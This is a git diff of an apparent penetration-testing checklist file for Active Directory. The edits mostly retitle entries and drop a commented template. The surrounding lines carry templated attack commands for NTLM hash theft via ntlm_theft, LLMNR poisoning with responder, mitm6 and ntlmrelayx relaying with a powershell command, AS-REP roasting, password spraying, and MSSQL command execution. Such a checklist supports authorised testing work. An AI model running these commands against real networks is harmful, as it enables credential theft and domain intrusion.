@@ -3,7 +3,7 @@ checklist["windows_ad"] = [
         chapter: "1. Preparation",
         checks: [
             {
-                title: "nxc - generate krb5.conf + hosts file",
+                title: "krb5.conf + hosts (netexec)",
                 description: "Generate a krb5.conf file and a hosts file for kerberos authentication using nxc.",
                 code: `# 1. Generate a record for the /etc/hosts file (appends it)
 nxc smb {{RHOST}} --generate-hosts-file /etc/hosts
@@ -19,7 +19,7 @@ nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
         chapter: "2. AD status : no users, no passwords",
         checks: [
             {
-                title: "ridenum.py - Enumerate users via RID cycling",
+                title: "ridenum.py - RID cycling",
                 description: "Utilize ridenum.py to enumerate users in the Active Directory by cycling through Relative Identifiers (RIDs).",
                 code: `# 1. Enumerate user accounts from a domain
 ridenum.py {{RHOST}} 500 50000
@@ -29,7 +29,7 @@ ridenum.py {{RHOST}} 500 5000 Guest ''`,
                 code_language: bash,
             },
             {
-                title: "ldapsearch - Anonymous LDAP Enumeration",
+                title: "ldapsearch - Anonymous LDAP enumeration",
                 description: "Utilize ldapsearch to perform anonymous LDAP queries against the Active Directory to gather information about users, groups, and other directory objects.",
                 code: `# 1. use ldapsearch to get the base namingcontext of the host
 ldapsearch -H ldap://{{RHOST}} -x -s base namingContexts
@@ -50,7 +50,7 @@ ldapsearch -H ldap://{{RHOST}} -x -b "DC={{DOMAIN}},DC={{ROOTDNS}}"
                 code_language: bash,
             },
             {
-                title: "rpcclient - Anonymous RPC Enumeration",
+                title: "rpcclient - Anonymous RPC enumeration",
                 description: "Utilize rpcclient to connect to the target system and enumerate users, groups and more.",
                 code: `# 1. utilize rpcclient with a null authentication session
 rpcclient -U '' -N {{RHOST}}
@@ -87,7 +87,7 @@ nxc smb {{RHOST}} -u 'guest' -p '' --shares
                 code_language: bash,
             },
             {
-                title: "kerbrute - Username enumeration",
+                title: "kerbrute - Kerberos username enumeration",
                 description: "Utilize kerbrute to perform a brute-force attack on valid usernames via Kerberos pre-authentication.",
                 code: `# 1A. brute-force valid usernames via Kerberos pre-authentication
 kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} /usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt
@@ -115,7 +115,7 @@ python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
                 code_language: bash,
             },
             {
-                title: "ntlm_theft - Writable SMB share",
+                title: "ntlm_theft - NTLMv2 hash theft via writable share",
                 description: "Utilize ntlm_theft to generate multiple payloads and upload them to a writable SMB share for NTLMv2 hash theft.",
                 code: `# 1. generate multiple payloads with ntlm_theft
 python3 ntlm_theft.py -g all -s {{LHOST}} -f malicious
@@ -138,7 +138,7 @@ responder -I {{NIC}} -A -v
                 code_language: bash,
             },
             {
-                title: "mitm6 - IPv6 DNS takeover",
+                title: "mitm6 - IPv6 DNS takeover + NTLM relay",
                 description: "Utilize mitm6 with ntlmrelayx to perform an IPv6 DNS takeover attack in an Active Directory environment.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
@@ -165,7 +165,7 @@ mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
 ##### END EXPLOITATION`
             },
             {
-                title: "responder - LLMNR poisoning attack",
+                title: "responder - LLMNR/NBT-NS poisoning",
                 description: "Use 'responder' to perform LLMNR poisoning in an Active Directory environment.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
@@ -186,7 +186,7 @@ responder -I {{NIC}} -Pv
 ##### END EXPLOITATION`
             },
             {
-                title: "responder/ntlm relay - SMB-relay attack",
+                title: "ntlmrelayx - SMB relay attack",
                 description: "Use 'ntlmrelayx' with responder to perform SMB relay attacks in an Active Directory environment & capture hashes.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
@@ -227,7 +227,7 @@ sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell 
         chapter: "3. AD status : valid users, no passwords",
         checks: [
             {
-                title: "ASREPROAST - Impacket's GetNPUsers.py",
+                title: "GetNPUsers.py - AS-REP roasting",
                 description: "Utilize Impacket's GetNPUsers.py to request AS-REP responses for users that do not require pre-authentication, allowing for offline password cracking.",
                 code: `# 1. Retrieve all - AS-REP roastable accounts from the domain in hashcat format (domain users samaccount names in users.txt)
 GetNPUsers.py '{{DOMAIN}}'.'{{ROOTDNS}}'/ -usersfile users.txt -format hashcat -outputfile hashes.asreproast
@@ -237,7 +237,7 @@ nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --asreproast asreproast.t
                 code_language: bash,
             },
             {
-                title: "nxc - password spraying (common passwords & users)",
+                title: "nxc - password spraying (common passwords)",
                 description: "Utilize nxc to perform password spraying attacks against SMB shares on the target system using a list of common passwords.",
                 code: `###### FIRST CHECK THE LOCKOUT POLICY! #####
 # 1. password spray with a list of common passwords against a list of users
@@ -257,7 +257,7 @@ nxc smb {{RHOST}} -u users.txt -p users-uppercase.txt
                 code_language: bash,
             },
             {
-                title: "nxc - password spraying (cewl, keywords & seasons)",
+                title: "nxc - Password spraying (cewl, keywords & seasons)",
                 description: "Utilize nxc to perform password spraying attacks against SMB shares on the target system using a list of generated passwords based on keywords.",
                 code: `###### FIRST CHECK THE LOCKOUT POLICY! #####
 # 1. generate a list of keywords based on the content of the target website (if accessible) with cewl
@@ -291,19 +291,13 @@ nxc smb {{RHOST}} -u users.txt -p cewler-munged.txt
 nxc smb {{RHOST}} -u users.txt -p kw_seasons.txt`,
                 code_language: bash,
             },
-            // {
-            //     title: "",
-            //     description: "",
-            //     code: ``,
-            //     code_language: bash,
-            // },
         ]
     },
     {
         chapter: "4. AD status : valid low-priviliged user",
         checks: [
             {
-                title: "bloodhound-python && bloodhound-ce",
+                title: "bloodhound-python - AD graph collection",
                 description: "Gather information about the Active Directory environment using bloodhound-python and visualize it with bloodhound-ce.",
                 code: `# 1. OPTION 1: bloodhound ingestor bloodhound-python (bloodhound-ce)
 bloodhound-python -v -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -dc '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -ns {{NAMESERVER}} -c All
@@ -313,7 +307,7 @@ nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSW
                 code_language: bash,
             },
             {
-                title: "ldapdomaindump",
+                title: "ldapdomaindump - LDAP domain enumeration",
                 description: "Gather LDAP information using ldapdomaindump.",
                 code: `# 1. Collect all data from a domain using ldapdomaindump
 # 1A. Make sure you have the domain, in this case domain.local, saved in your /etc/hosts folder
@@ -344,7 +338,7 @@ nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --kerberoast kerberoast.t
                 code_language: bash,
             },
             {
-                title: "nxc - quick-win vulnerabilities",
+                title: "nxc - quick-win vulnerability checks",
                 description: "Checks for multiple vulnerabilities in the Active Directory environment using nxc (DOES NOT EXPLOIT IT).",
                 code: `# 1. check for multiple vulnerabilities in the AD environment (use latest version of nxc)
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflection -M zerologon -M printnightmare -M smbghost -M ms17-010 -M coerce_plus`,
@@ -378,7 +372,7 @@ put <file.txt>
                 code_language: bash,
             },
             {
-                title: "certipy",
+                title: "certipy - AD CS enumeration",
                 description: "Use certipy to check for certificate-based attacks and enumeration.",
                 code: `# 1. Enumerate all available certificate templates in the domain
 certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {{RHOST}} -vulnerable -enabled
@@ -388,14 +382,14 @@ certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {
                 code_language: bash,
             },
             {
-                title: "enum4linux - authenticated",
+                title: "enum4linux - Authenticated enumeration",
                 description: "Use enum4linux to enumerate information from Windows and Samba systems.",
                 code: `# 1. run enum4linux with authentication
 enum4linux-ng -A -u '{{DOMAIN}}'/'{{USERNAME}}' -p '{{PASSWORD}}' {{RHOST}}`,
                 code_language: bash,
             },
             {
-                title: "mssqlclient.py - guest/ authenticated access",
+                title: "mssqlclient.py - MSSQL enumeration & exploitation",
                 description: "Use mssqlclient.py to perform mssql enumeration",
                 code: `# 1. connect to a remote host
 mssqlclient.py -windows-auth '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}}
@@ -428,21 +422,20 @@ EXEC sp_configure 'show advanced options', 0;
 RECONFIGURE;`,
                 code_language: bash,
             },
-
         ]
     },
     {
         chapter: "5. AD status : stuck on a low-privileged user",
         checks: [
             {
-                title: "nxc - password spraying",
+                title: "nxc - password spraying (all combos)",
                 description: "Check all username and password combinations with nxc against SMB shares on the target system.",
                 code: `# 1. nxc - password spraying
 nxc smb {{RHOST}} -u users.txt -p users.txt`,
                 code_language: bash,
             },
             {
-                title: "nxc - enumerate shares for all users",
+                title: "nxc - share enumeration per user",
                 description: "Check if you can access any other shares with your user(s) using nxc.",
                 code: `# 1. check if you can access any other shares with your user(s)
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares
@@ -452,7 +445,7 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares -M spider_plus`,
                 code_language: bash,
             },
             {
-                title: "ldapdomaindump - enumerate all attributes",
+                title: "ldapdomaindump - review LDAP attributes",
                 description: "Double check all the LDAP information using ldapdomaindump.",
                 code: `# 1. use bat to read all the json files in the ldapdomaindump output folder
 bat '*.json'`,
